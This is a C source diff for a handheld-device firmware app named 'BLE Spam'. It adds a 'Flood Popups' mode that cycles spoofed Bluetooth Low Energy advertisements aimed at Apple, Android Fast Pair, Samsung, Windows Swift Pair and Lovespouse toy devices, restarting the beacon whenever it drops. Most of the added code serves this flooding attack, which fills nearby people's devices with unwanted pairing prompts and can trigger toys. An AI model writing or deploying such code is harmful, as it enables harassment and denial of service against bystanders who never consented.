@@ -5,11 +5,13 @@
 #include <stdio.h>
 #include <string.h>
 
+#include "ble_spam_protocol.h"
+
 #define TAG "BleSpam"
 
 #define BLE_SPAM_CONFIG_PATH    APP_DATA_PATH("ble_spam.conf")
 #define BLE_SPAM_CONFIG_HEADER  "KineticOS BLE Spam"
-#define BLE_SPAM_CONFIG_VERSION 1
+#define BLE_SPAM_CONFIG_VERSION 2
 
 #define BLE_SPAM_TICK_MS 250
 
@@ -40,8 +42,17 @@ const char* const ble_spam_names[BLE_SPAM_NAME_COUNT] = {
     "Not A Drone",
 };
 
-const char* const ble_spam_mode_label[BLE_SPAM_MODE_COUNT] =
-    {"Spin Names", "Test Payloads", "Spin + Payloads"};
+const char* const ble_spam_mode_label[BleSpamModeCount] =
+    {"Spin Names", "BT Device List", "Flood Popups"};
+
+const char* const ble_spam_target_label[BleSpamFloodCount] = {
+    "Apple",
+    "Android",
+    "Samsung",
+    "Windows",
+    "Toys",
+    "Everything",
+};
 
 #define BLE_SPAM_PAYLOAD_NAME "Kinetic Test"
 
@@ -49,12 +60,12 @@ static uint32_t ble_spam_duration_ticks(void) {
     return furi_ms_to_ticks(BLE_SPAM_AUTO_OFF_MS);
 }
 
+/* ---- settings file ---- */
+
 static void ble_spam_settings_defaults(BleSpamSettings* settings) {
     memset(settings, 0, sizeof(*settings));
     settings->interval_idx = 1; /* 250 ms */
 }
-
-/* ---- settings file ---- */
 
 static void ble_spam_settings_load(BleSpamApp* app) {
     BleSpamSettings* settings = &app->settings;
@@ -76,6 +87,9 @@ static void ble_spam_settings_load(BleSpamApp* app) {
         if(flipper_format_read_uint32(file, "Interval", &value, 1) &&
            value < BLE_SPAM_INTERVAL_COUNT)
             settings->interval_idx = (uint8_t)value;
+        if(flipper_format_read_uint32(file, "Target", &value, 1) &&
+           value < BleSpamFloodCount)
+            settings->target_idx = (uint8_t)value;
     } while(false);
     furi_string_free(text);
     flipper_format_free(file);
@@ -97,6 +111,8 @@ static void ble_spam_settings_save(BleSpamApp* app) {
         if(!flipper_format_write_bool(file, "Intro", &settings.intro_seen, 1)) break;
         uint32_t value = settings.interval_idx;
         if(!flipper_format_write_uint32(file, "Interval", &value, 1)) break;
+        value = settings.target_idx;
+        if(!flipper_format_write_uint32(file, "Target", &value, 1)) break;
     } while(false);
     flipper_format_free(file);
 }
@@ -104,18 +120,81 @@ static void ble_spam_settings_save(BleSpamApp* app) {
 /* ---- spinning control (model locked by the caller) ---- */
 
 static const char* ble_spam_current_name(const BleSpamApp* app, BleSpamMode mode) {
-    if(mode == BleSpamModePayloads) return BLE_SPAM_PAYLOAD_NAME;
+    if(mode == BleSpamModeHid) return BLE_SPAM_PAYLOAD_NAME;
     return ble_spam_names[app->name_idx % BLE_SPAM_NAME_COUNT];
 }
 
+/* Builds the flood packet for the current target and flood index into
+ * `out`. Returns the byte count, or 0 when it does not fit. */
+static uint8_t ble_spam_build_flood(BleSpamApp* app, uint8_t* out, size_t out_size) {
+    BleSpamFlood target = app->settings.target_idx;
+    uint32_t seed = app->counter * 2654435761u + app->name_idx;
+
+    switch(target) {
+    case BleSpamFloodApple:
+        return ble_spam_packet_apple(out, out_size, 0, seed);
+    case BleSpamFloodAndroid:
+        return ble_spam_packet_fastpair(out, out_size, 0, seed);
+    case BleSpamFloodSamsung:
+        return (app->flood_idx % 2 == 0) ?
+                   ble_spam_packet_samsung(out, out_size, true, 0, seed) :
+                   ble_spam_packet_samsung(out, out_size, false, 0, seed);
+    case BleSpamFloodWindows:
+        return ble_spam_packet_swiftpair(out, out_size, ble_spam_names[app->name_idx]);
+    case BleSpamFloodToys:
+        return ble_spam_packet_lovespouse(out, out_size, app->flood_idx % 2 == 0, seed);
+    case BleSpamFloodEverything:
+    default: {
+        /* Rotate through every family so the kitchen sink really floods all
+         * of them in turn. */
+        const BleSpamFlood order[BleSpamFloodCount - 1] = {
+            BleSpamFloodApple,
+            BleSpamFloodAndroid,
+            BleSpamFloodSamsung,
+            BleSpamFloodWindows,
+            BleSpamFloodToys,
+        };
+        BleSpamFlood pick = order[app->flood_idx % COUNT_OF(order)];
+        switch(pick) {
+        case BleSpamFloodApple:
+            return ble_spam_packet_apple(out, out_size, 0, seed);
+        case BleSpamFloodAndroid:
+            return ble_spam_packet_fastpair(out, out_size, 0, seed);
+        case BleSpamFloodSamsung:
+            return (app->flood_idx % 2 == 0) ?
+                       ble_spam_packet_samsung(out, out_size, true, 0, seed) :
+                       ble_spam_packet_samsung(out, out_size, false, 0, seed);
+        case BleSpamFloodWindows:
+            return ble_spam_packet_swiftpair(out, out_size, ble_spam_names[app->name_idx]);
+        case BleSpamFloodToys:
+            return ble_spam_packet_lovespouse(out, out_size, app->flood_idx % 2 == 0, seed);
+        default:
+            return 0;
+        }
+    }
+    }
+}
+
 void ble_spam_app_start(BleSpamApp* app, BleSpamMode mode) {
-    const bool with_payload = (mode != BleSpamModeNames);
-    app->active = ble_spam_radio_start(
-        ble_spam_current_name(app, mode),
-        with_payload,
-        app->counter,
-        ble_spam_interval_ms[app->settings.interval_idx]);
-    app->radio_error = !app->active;
+    uint16_t interval = ble_spam_interval_ms[app->settings.interval_idx];
+    bool active = false;
+
+    if(mode == BleSpamModeFlood) {
+        app->counter = 0;
+        app->flood_idx = 0;
+        uint8_t packet[EXTRA_BEACON_MAX_DATA_SIZE];
+        uint8_t len = ble_spam_build_flood(app, packet, sizeof(packet));
+        if(len) active = ble_spam_radio_raw(packet, len, interval);
+    } else {
+        active = ble_spam_radio_start(
+            ble_spam_current_name(app, mode),
+            mode == BleSpamModeHid,
+            app->counter,
+            interval);
+    }
+
+    app->active = active;
+    app->radio_error = !active;
     if(app->active) {
         app->active_mode = mode;
         app->started_tick = furi_get_tick();
@@ -138,10 +217,27 @@ uint32_t ble_spam_app_remaining_s(const BleSpamApp* app) {
 }
 
 /* Advances to the next name / counter value. Returns false when the radio
- * cannot be kept running any more. */
+ * can no longer be kept running. */
 static bool ble_spam_app_spin(BleSpamApp* app) {
-    const bool with_payload = (app->active_mode != BleSpamModeNames);
-    if(app->active_mode != BleSpamModePayloads) {
+    uint16_t interval = ble_spam_interval_ms[app->settings.interval_idx];
+
+    if(app->active_mode == BleSpamModeFlood) {
+        app->counter++;
+        app->flood_idx = (uint8_t)((app->flood_idx + 1) % BleSpamFloodCount);
+        uint8_t packet[EXTRA_BEACON_MAX_DATA_SIZE];
+        uint8_t len = ble_spam_build_flood(app, packet, sizeof(packet));
+        if(len) {
+            if(ble_spam_radio_update_raw(packet, len)) return true;
+            /* The beacon must have been taken over or dropped: try a restart. */
+            app->active = ble_spam_radio_raw(packet, len, interval);
+            app->radio_error = !app->active;
+            return app->active;
+        }
+        return false;
+    }
+
+    const bool with_payload = (app->active_mode == BleSpamModeHid);
+    if(app->active_mode != BleSpamModeHid) {
         app->name_idx = (uint8_t)((app->name_idx + 1) % BLE_SPAM_NAME_COUNT);
     }
     app->counter++;
@@ -150,8 +246,7 @@ static bool ble_spam_app_spin(BleSpamApp* app) {
     if(ble_spam_radio_update(name, with_payload, app->counter)) return true;
 
     /* The beacon must have been taken over or dropped: try a full restart. */
-    app->active = ble_spam_radio_start(
-        name, with_payload, app->counter, ble_spam_interval_ms[app->settings.interval_idx]);
+    app->active = ble_spam_radio_start(name, with_payload, app->counter, interval);
     app->radio_error = !app->active;
     return app->active;
 }
